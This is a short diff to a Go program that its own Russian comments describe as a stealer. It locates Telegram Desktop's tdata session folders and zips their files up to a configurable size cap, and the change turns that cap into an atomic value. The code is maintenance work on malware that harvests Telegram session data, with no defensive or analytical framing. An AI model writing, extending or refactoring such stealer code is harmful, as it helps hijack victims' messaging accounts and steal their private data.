@@ -14,11 +14,12 @@ import (
 	"os"
 	"path/filepath"
 	"strings"
+	"sync/atomic"
 	"time"
 )
 
 // stealMax — потолок размера сборов стилеров (МиБ-конфиг задаёт значение).
-var stealMax = int64(200 << 20)
+var stealMax = func() *atomic.Int64 { v := &atomic.Int64{}; v.Store(200 << 20); return v }()
 
 // tdataCandidates — куда кладёт Telegram Desktop (установленная и переносная).
 func tdataCandidates() []string {
@@ -96,7 +97,7 @@ func zipTdata(dir string, files []string) ([]byte, error) {
 	now := time.Now()
 	var total int64
 	for _, f := range files {
-		if total > stealMax {
+		if total > stealMax.Load() {
 			break
 		}
 		rel, err := filepath.Rel(dir, f)
